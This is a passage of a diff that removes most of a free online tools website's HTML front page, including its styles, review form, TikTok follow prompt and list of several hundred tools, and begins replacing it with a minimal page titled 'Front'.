@@ -1,1019 +1,135 @@
-<!DOCTYPE html>
-<html lang="en">
+<!doctype html>
+<html>
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<link rel="manifest" href="manifest.json">
-<meta name="description" content="ToolMela - Free online tools for PDF, images, text, calculators, converters and more.">
-<title>ToolMela - Free Online Tools</title>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/jspdf/2.5.1/jspdf.umd.min.js"></script>
-<script src="https://cdnjs.cloudflare.com/ajax/libs/pdf-lib/1.17.1/pdf-lib.min.js"></script>
-<script type="module">
-import * as pdfjsLib from "https://cdnjs.cloudflare.com/ajax/libs/pdf.js/4.4.168/pdf.min.mjs";
-window.pdfjsLib = pdfjsLib;
-pdfjsLib.GlobalWorkerOptions.workerSrc = "https://cdnjs.cloudflare.com/ajax/libs/pdf.js/4.4.168/pdf.worker.min.mjs";
-</script>
-<style>
-:root{--p:#4f46e5;--bg:#f5f7fb;--card:#fff;--text:#172033;--muted:#667085;--line:#e4e7ec}
-*{box-sizing:border-box}body{margin:0;background:var(--bg);color:var(--text);font-family:Arial,Helvetica,sans-serif}
-header{position:sticky;top:0;z-index:20;background:#fff;border-bottom:1px solid var(--line)}
-.nav{max-width:1150px;margin:auto;padding:14px 18px;display:flex;align-items:center;gap:18px}
-.logo{font-size:25px;font-weight:800;color:var(--p);white-space:nowrap}.logo span{color:#111827}
-.search{flex:1;max-width:500px;margin:auto}.search input{width:100%;padding:12px 16px;border:1px solid #d0d5dd;border-radius:12px;font-size:15px;outline:0}.search input:focus{border-color:var(--p)}
-.hero{max-width:1150px;margin:25px auto 10px;padding:10px 18px;text-align:center}.hero h1{font-size:36px;margin:10px 0}.hero p{color:var(--muted);font-size:16px}
-.categories{max-width:1150px;margin:18px auto;padding:0 18px;display:flex;gap:8px;overflow:auto}.cat{border:1px solid var(--line);background:#fff;border-radius:999px;padding:9px 14px;white-space:nowrap;cursor:pointer}.cat.active,.cat:hover{background:var(--p);color:#fff}
-.grid{max-width:1150px;margin:18px auto 50px;padding:0 18px;display:grid;grid-template-columns:repeat(auto-fill,minmax(220px,1fr));gap:15px}
-.tool{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:18px;cursor:pointer;transition:.18s;box-shadow:0 3px 12px #10182808}.tool:hover{transform:translateY(-3px);box-shadow:0 10px 25px #10182814}.icon{font-size:30px}.tool h3{margin:10px 0 6px;font-size:17px}.tool p{margin:0;color:var(--muted);font-size:13px;line-height:1.45}.tag{display:inline-block;margin-top:12px;font-size:11px;background:#eef2ff;color:#3730a3;padding:4px 8px;border-radius:20px}
-.count{max-width:1150px;margin:0 auto;padding:0 18px;color:var(--muted);font-size:13px}
-.modal{display:none;position:fixed;inset:0;background:#0008;z-index:50;padding:15px;overflow:auto}.modal.show{display:block}.box{background:#fff;max-width:760px;margin:30px auto;border-radius:18px;padding:20px;position:relative}.close{position:absolute;right:15px;top:12px;border:0;background:#f2f4f7;border-radius:50%;width:38px;height:38px;font-size:20px;cursor:pointer}.box h2{margin:0 45px 6px 0}.desc{color:var(--muted);font-size:14px;margin-bottom:18px}
-label{display:block;font-weight:700;margin:13px 0 7px}input,textarea,select{width:100%;padding:11px 12px;border:1px solid #d0d5dd;border-radius:10px;font-size:15px;background:#fff}textarea{min-height:130px;resize:vertical}.row{display:grid;grid-template-columns:1fr 1fr;gap:12px}.btns{display:flex;gap:9px;flex-wrap:wrap;margin-top:15px}button.action{border:0;border-radius:10px;padding:11px 15px;background:var(--p);color:#fff;font-weight:700;cursor:pointer}button.secondary{background:#e5e7eb;color:#111827}.result{margin-top:15px;padding:14px;border-radius:10px;background:#f8fafc;border:1px solid var(--line);white-space:pre-wrap;overflow:auto}
-.upload{border:2px dashed #818cf8;background:#f8f8ff;border-radius:13px;padding:24px;text-align:center;cursor:pointer}.upload input{display:none}
-.preview{display:grid;grid-template-columns:repeat(auto-fill,minmax(120px,1fr));gap:10px;margin-top:12px}.preview img{width:100%;height:110px;object-fit:contain;background:#eee;border-radius:8px}
-footer{text-align:center;padding:35px 15px;background:#111827;color:#cbd5e1}footer strong{color:#fff}
-@media(max-width:650px){.nav{flex-wrap:wrap}.search{order:3;flex-basis:100%}.hero h1{font-size:28px}.grid{grid-template-columns:repeat(2,minmax(0,1fr));padding:0 10px}.tool{padding:14px}.row{grid-template-columns:1fr}.hero{padding:10px}}
-@media(max-width:390px){.grid{grid-template-columns:1fr}}
-
-/* Review system */
-.reviews{max-width:1150px;margin:0 auto 50px;padding:0 18px}
-.review-card{background:#fff;border:1px solid var(--line);border-radius:16px;padding:20px;box-shadow:0 3px 12px #10182808}
-.review-grid{display:grid;grid-template-columns:minmax(0,360px) 1fr;gap:20px}
-.review-form{background:#f8fafc;border:1px solid var(--line);border-radius:14px;padding:16px}
-.stars{display:flex;gap:4px;margin:8px 0 12px}
-.star{border:0;background:transparent;font-size:30px;padding:0;cursor:pointer;opacity:.35}
-.star.selected{opacity:1}
-.review-list{display:grid;gap:12px}
-.review-item{border:1px solid var(--line);border-radius:12px;padding:14px;background:#fff}
-.review-top{display:flex;justify-content:space-between;gap:10px;align-items:center}
-.review-name{font-weight:700}
-.review-stars{letter-spacing:2px}
-.review-date{font-size:12px;color:var(--muted)}
-.review-empty{color:var(--muted);padding:12px 0}
-.review-note{font-size:12px;color:var(--muted);margin-top:8px}
-@media(max-width:700px){.review-grid{grid-template-columns:1fr}}
-
-
-/* ToolMela 500 upgrade */
-:root{--bg:#f7f8fc;--card:#fff;--text:#101828;--muted:#667085;--line:#e4e7ec;--p:#635bff}
-body.dark{--bg:#0b1020;--card:#121a2b;--text:#f2f4f7;--muted:#98a2b3;--line:#263247}
-body{background:var(--bg);color:var(--text)}
-.tool,.box,.review-card,.review-form,.review-item{background:var(--card);color:var(--text);border-color:var(--line)}
-input,textarea,select{background:var(--card);color:var(--text);border-color:var(--line)}
-.theme-btn{border:1px solid var(--line);background:var(--card);color:var(--text);border-radius:10px;padding:9px 12px;cursor:pointer;font-weight:700}
-.theme-bar{display:flex;gap:8px;justify-content:center;flex-wrap:wrap;margin:10px 15px}
-.follow-gate{position:fixed;inset:0;background:#000b;z-index:9999;display:none;align-items:center;justify-content:center;padding:18px}
-.follow-gate.show{display:flex}.gate-box{max-width:430px;width:100%;background:var(--card);color:var(--text);border-radius:20px;padding:25px;text-align:center;box-shadow:0 20px 60px #0005}
-.tiktok-btn{display:inline-block;background:#111;color:#fff;padding:13px 20px;border-radius:12px;text-decoration:none;font-weight:800;margin:10px 5px}
-.gate-unlock{border:0;background:var(--p);color:#fff;padding:13px 20px;border-radius:12px;font-weight:800;cursor:pointer;margin:10px 5px}
-.review-jump{display:inline-block;margin:12px auto;padding:12px 20px;border-radius:12px;background:var(--p);color:#fff;text-decoration:none;font-weight:800}
-.catalog-badge{font-size:11px;opacity:.65;margin-top:8px}
-
-</style>
+<meta charset="utf-8">
+<link rel="icon" href="data:,">
+<title>Front</title>
 </head>
 <body>
-<header><div class="nav"><div class="logo">Tool<span>Mela</span></div><div class="search"><input id="search" placeholder="🔎 Search 500+ tools..."></div></div></header>
-
-<div class="theme-bar">
-  <button class="theme-btn" onclick="setTheme('light')">☀️ Light</button>
-  <button class="theme-btn" onclick="setTheme('dark')">🌙 Dark</button>
-  <button class="theme-btn" onclick="setTheme('auto')">⚙️ Auto</button>
-  <a class="review-jump" href="#reviews">⭐ Reviews</a>
-</div>
-
-
-<section class="hero"><h1>Free Online Tools</h1><p>PDF, Image, Text, Calculator, Converter, Developer & Daily tools — all in one place.</p></section>
-<div class="categories" id="cats"></div>
-<div class="count" id="count"></div>
-<section style="max-width:1150px;margin:18px auto;padding:0 18px;"><div style="background:#fff;border:1px solid #e4e7ec;border-radius:16px;padding:18px;text-align:center;box-shadow:0 3px 12px #10182808;"><h2 style="margin:0 0 8px;">📱 Install ToolMela</h2><p style="color:#667085;margin:0 0 14px;">Get quick access to ToolMela from your phone.</p><button id="installBtn" class="action" style="border:0;border-radius:10px;padding:11px 18px;background:#4f46e5;color:#fff;font-weight:700;cursor:pointer;">📲 Install App</button></div></section>
-<main class="grid" id="grid"></main>
-
-
-<div style="text-align:center"><a class="review-jump" href="#reviews">⭐ Leave a Review</a></div>
-<section class="reviews" id="reviews">
-  <div class="review-card">
-    <h2 style="margin-top:0">⭐ User Reviews</h2>
-    <p style="color:var(--muted)">Share your experience with ToolMela.</p>
-    <div class="review-grid">
-      <div class="review-form">
-        <label for="reviewName">Your name</label>
-        <input id="reviewName" maxlength="40" placeholder="Enter your name">
-        <label>Rating</label>
-        <div class="stars" id="starPicker" aria-label="Choose rating">
-          <button class="star" data-star="1" aria-label="1 star">★</button>
-          <button class="star" data-star="2" aria-label="2 stars">★</button>
-          <button class="star" data-star="3" aria-label="3 stars">★</button>
-          <button class="star" data-star="4" aria-label="4 stars">★</button>
-          <button class="star" data-star="5" aria-label="5 stars">★</button>
-        </div>
-        <label for="reviewText">Your review</label>
-        <textarea id="reviewText" maxlength="500" placeholder="Write your review..."></textarea>
-        <div class="btns">
-          <button class="action" onclick="submitReview()">Submit Review</button>
-        </div>
-        <div class="review-note">Reviews are stored online and visible to all visitors.</div>
-      </div>
-      <div>
-        <div id="reviewSummary" class="result" style="margin-top:0"></div>
-        <div id="reviewList" class="review-list" style="margin-top:12px"></div>
-      </div>
-    </div>
-  </div>
-</section>
-
-
-<div class="follow-gate" id="followGate">
-  <div class="gate-box">
-    <div style="font-size:48px">🎵</div>
-    <h2>Follow us on TikTok first</h2>
-    <p>Follow <strong id="tiktokIdText">@ahmadhashmi1616</strong> on TikTok, then tap “I Followed” to unlock the tools.</p>
-    <a id="tiktokFollowLink" class="tiktok-btn" href="https://www.tiktok.com/@ahmadhashmi1616" target="_blank" rel="noopener">🎵 Follow on TikTok</a>
-    <button class="gate-unlock" onclick="unlockTools()">✅ I Followed — Use Tools</button>
-    <p style="font-size:12px;opacity:.7">Note: GitHub Pages cannot automatically verify a TikTok follow, so this uses an honor-system unlock.</p>
-  </div>
-</div>
-
-<footer><strong>ToolMela</strong><br><br>Free online tools for everyone.<br><small>Use tools directly in your browser.</small><br><br><strong>Created by Ahmad Hashmi</strong></footer>
-
-<div class="modal" id="modal"><div class="box"><button class="close" onclick="closeModal()">×</button><h2 id="mtitle"></h2><div class="desc" id="mdesc"></div><div id="body"></div></div></div>
-
-<script>
-const tools=[
-["📄","Image to PDF","PDF","Convert multiple pictures into one PDF.","imagepdf"],
-["📝","Text to PDF","PDF","Write text and download it as PDF.","textpdf"],
-["🖼️","Image Compressor","Image","Compress an image and download it.","compress"],
-["📐","Image Resizer","Image","Resize an image by width and height.","resize"],
-["🔄","Image Converter","Image","Convert JPG, PNG or WEBP images.","convertimg"],
-["🖼️","Image to Base64","Image","Convert an image to Base64 text.","base64"],
-["🔤","Word Counter","Text","Count words, characters and lines.","wordcount"],
-["🔠","Case Converter","Text","Convert text to upper, lower, title or sentence case.","case"],
-["🧹","Remove Extra Spaces","Text","Clean repeated spaces and blank lines.","spaces"],
-["↩️","Reverse Text","Text","Reverse text instantly.","reverse"],
-["🔢","Text to Binary","Text","Convert text into binary.","binary"],
-["🔐","Password Generator","Security","Generate strong random passwords.","password"],
-["🔑","UUID Generator","Developer","Generate UUIDs.","uuid"],
-["🧾","JSON Formatter","Developer","Format or validate JSON.","json"],
-["🔗","URL Encoder","Developer","Encode text for URLs.","urlencode"],
-["🔓","URL Decoder","Developer","Decode URL encoded text.","urldecode"],
-["🧮","Calculator","Calculator","Basic calculator.","calc"],
-["💯","Percentage Calculator","Calculator","Calculate percentage of a number.","percent"],
-["📈","Profit Calculator","Calculator","Calculate profit and profit percentage.","profit"],
-["🏷️","Discount Calculator","Calculator","Calculate sale price after discount.","discount"],
-["💰","Tip Calculator","Calculator","Calculate tip and split bill.","tip"],
-["📊","Average Calculator","Calculator","Calculate average of numbers.","average"],
-["➕","Add Numbers","Calculator","Add a list of numbers.","add"],
-["✖️","Multiply Numbers","Calculator","Multiply a list of numbers.","multiply"],
-["⚖️","BMI Calculator","Health","Calculate BMI from height and weight.","bmi"],
-["📏","Length Converter","Converter","Convert mm, cm, m, km, inch, ft, yard and mile.","length"],
-["⚖️","Weight Converter","Converter","Convert kg, g, lb and oz.","weight"],
-["🌡️","Temperature Converter","Converter","Convert Celsius, Fahrenheit and Kelvin.","temp"],
-["🕒","Time Converter","Converter","Convert hours, minutes and seconds.","time"],
-["📦","Data Size Converter","Converter","Convert bytes, KB, MB and GB.","data"],
-["💱","Currency Calculator","Converter","Quick currency calculation using a rate you enter.","currency"],
-["📅","Age Calculator","Date","Calculate age from date of birth.","age"],
-["📆","Days Between Dates","Date","Find the number of days between two dates.","datediff"],
-["➕","Add Days to Date","Date","Add days to a selected date.","adddays"],
-["📅","Weekday Finder","Date","Find the weekday for any date.","weekday"],
-["⏱️","Countdown","Date","Create a countdown to a date/time.","countdown"],
-["🕐","Unix Timestamp","Date","Convert Unix timestamp and date.","unix"],
-["🎲","Random Number","Generator","Generate random numbers.","random"],
-["🔢","Number to Words","Generator","Convert a number into English words.","numwords"],
-["🎨","HEX Color Picker","Generator","Pick a color and copy its HEX value.","color"],
-["🌈","Gradient Generator","Generator","Create a CSS linear gradient.","gradient"],
-["📋","Lorem Ipsum","Generator","Generate placeholder text.","lorem"],
-["🆔","QR Code Generator","Generator","Create a QR code from text or URL.","qr"],
-["🔗","Link Cleaner","Text","Remove tracking parameters from a URL.","linkclean"],
-["🧮","Scientific Calculator","Calculator","Calculate common scientific expressions.","scientific"],
-["2️⃣","Number Sorter","Text","Sort numbers ascending or descending.","sort"],
-["🔡","Remove Duplicate Lines","Text","Remove duplicate lines from text.","dupes"],
-["🔍","Find & Replace","Text","Replace words in text.","replace"],
-["📏","Line Counter","Text","Count lines in text.","lines"],
-["🧮","Character Frequency","Text","Count character frequency.","freq"],
-["🗒️","Text Extractor","Text","Extract email addresses and URLs from text.","extract"],
-["✉️","Email Extractor","Text","Find email addresses in text.","emails"],
-["🌐","URL Extractor","Text","Find URLs in text.","urls"],
-["🔢","Roman Numeral Converter","Converter","Convert numbers to Roman numerals.","roman"],
-["🧩","Prime Checker","Calculator","Check whether a number is prime.","prime"],
-["🔢","Fibonacci Generator","Generator","Generate Fibonacci numbers.","fib"],
-["📐","Area Calculator","Calculator","Calculate rectangle, circle and triangle area.","area"],
-["📦","Volume Calculator","Calculator","Calculate box and cylinder volume.","volume"],
-["🛣️","Speed Converter","Converter","Convert km/h, mph and m/s.","speed"],
-["⚡","Power Converter","Converter","Convert watts, kilowatts and horsepower.","power"],
-["💾","Text File Maker","File","Turn text into a downloadable TXT file.","txtfile"],
-["📋","CSV Maker","File","Create a simple CSV file from rows.","csvfile"],
-["🖨️","Print Page","Utility","Print the current page.","print"],
-["📱","Device Info","Utility","View basic browser/device information.","device"],
-["📏","Aspect Ratio Calculator","Calculator","Calculate image/video aspect ratio.","aspect"],
-["🔒","HTML Escape","Developer","Escape HTML special characters.","htmlescape"],
-["🧰","CSS Minifier","Developer","Minify simple CSS text.","cssmin"],
-["🧰","JS Minifier","Developer","Minify simple JavaScript text.","jsmin"],
-["🔎","Text Compare","Text","Compare two pieces of text.","compare"],
-["⏳","Stopwatch","Utility","Simple browser stopwatch.","stopwatch"],
-["🔔","Character Limit","Text","Count text against a character limit.","limit"],
-["🧮","GPA Calculator","Calculator","Calculate GPA from grades and credit hours.","gpa"],
-["📎","Merge PDF","PDF","Combine multiple PDF files into one PDF.","mergepdf"],
-["🗂️","PDF Page Counter","PDF","Count pages in a PDF file.","pdfpages"],
-["📝","PDF Text Extractor","PDF","Extract selectable text from a PDF in your browser.","pdftext"],
-["🖼️","PDF to JPG","PDF","Convert PDF pages to JPG images.","pdftojpg"],
-["🖼️","Image Cropper","Image","Crop an image and download the result.","crop"],
-["🔄","Image Rotator","Image","Rotate an image by 90, 180 or 270 degrees.","rotate"],
-["↔️","Image Flipper","Image","Flip an image horizontally or vertically.","flip"],
-["⚫","Grayscale Image","Image","Convert an image to grayscale.","grayscale"],
-["🌐","Image to WebP","Image","Convert JPG or PNG images to WebP.","towebp"],
-["🧩","Base64 Encoder/Decoder","Developer","Encode text to Base64 or decode Base64 text.","base64text"],
-["🔐","JWT Decoder","Developer","Decode the header and payload of a JWT token.","jwt"],
-["🔗","Slug Generator","Text","Create a clean URL slug from text.","slug"],
-["🔢","Password Strength Checker","Security","Check password length and character variety locally.","passstrength"],
-["🗣️","Text to Speech","Utility","Read text aloud using your browser voice.","tts"],
-["🎙️","Speech to Text","Utility","Dictate speech into text using browser speech recognition.","stt"],
-["🎨","Random Color Generator","Generator","Generate random HEX colors.","randomcolor"],
-["📋","Meta Tag Generator","Developer","Generate HTML title and description meta tags.","metatags"],
-["📶","WiFi QR Generator","Generator","Create a QR code for a WiFi network.","wifiqr"],
-["🧾","Markdown to HTML","Developer","Convert basic Markdown to HTML.","markdown"],
-["📄", "PDF to Word", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "Word to PDF", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Compressor", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Splitter", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Merger", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Unlocker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Protector", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Page Extractor", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Page Deleter", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Page Reorder", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Page Rotator", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Metadata Remover", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Metadata Viewer", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Watermark", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Header Footer", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Cropper", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Deskew", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Repair Checker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Blank Page Finder", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Page Counter", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Text Extractor", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF to PNG", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF to GIF", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF to WebP", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF to BMP", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF to TIFF", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF to SVG", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Screenshot", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Compare", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Diff Checker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Bookmark Viewer", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Bookmark Remover", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Password Generator", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Permissions Checker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Form Filler", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Form Reset", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Image Extractor", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Font Inspector", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Size Calculator", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Print Cost Calculator", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Batch Renamer", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF File Name Cleaner", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Page Size Checker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "A4 PDF Maker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "A3 PDF Maker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "Letter PDF Maker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "Legal PDF Maker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "Invoice PDF Maker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "Resume PDF Maker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "Certificate PDF Maker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Cover Page Maker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Table of Contents Maker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Reading Time Calculator", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Word Count", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Character Count", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Line Count", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Image Count", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Link Extractor", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF URL Checker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Color Checker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Grayscale Checker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF DPI Checker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Quality Checker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF File Hash", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Base64 Encoder", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Base64 Decoder", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Data URI Maker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Preview Generator", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Thumbnail Maker", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Contact Sheet", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Page Labeler", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Page Numberer", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Batch Processor", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["📄", "PDF Filename Generator", "PDF", "Useful pdf utility for everyday tasks.", "catalog"],
-["🖼️", "JPG to PNG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "PNG to JPG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "JPG to WebP", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "PNG to WebP", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "WebP to JPG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "WebP to PNG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "HEIC to JPG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "HEIC to PNG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "GIF to JPG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "GIF to PNG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "BMP to JPG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "TIFF to JPG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "SVG to PNG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "SVG to JPG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Compressor", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Resizer", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Cropper", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Rotator", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Flipper", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Watermark", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Border Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Rounded Corners", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Shadow Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Background Color", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Grayscale", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Sepia", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Inverter", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Brightness", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Contrast", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Saturation", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Hue", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Blur", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Sharpen", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Pixelate", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Noise Reducer", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Aspect Ratio", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image DPI Calculator", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Size Calculator", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Dimension Checker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Color Picker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Palette Generator", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Dominant Color", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image EXIF Viewer", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image EXIF Remover", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Metadata Viewer", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Metadata Cleaner", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Filename Generator", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Contact Sheet", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Collage Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Splitter", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Slicer", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Sprite Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Base64 Encoder", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Base64 Decoder", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image Data URI Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image to Text", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image to ASCII", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image to SVG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Image to ICO", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "ICO to PNG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "ICO to JPG", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Favicon Generator", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "App Icon Generator", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "YouTube Thumbnail Maker", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Instagram Post Resizer", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Instagram Story Resizer", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "TikTok Video Resizer", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Facebook Cover Resizer", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "Facebook Post Resizer", "Image", "Useful image utility for everyday tasks.", "catalog"],
-["🖼️", "WhatsApp DP Resizer", "Image", "Useful image utility for everyday tasks.", "catalog"],
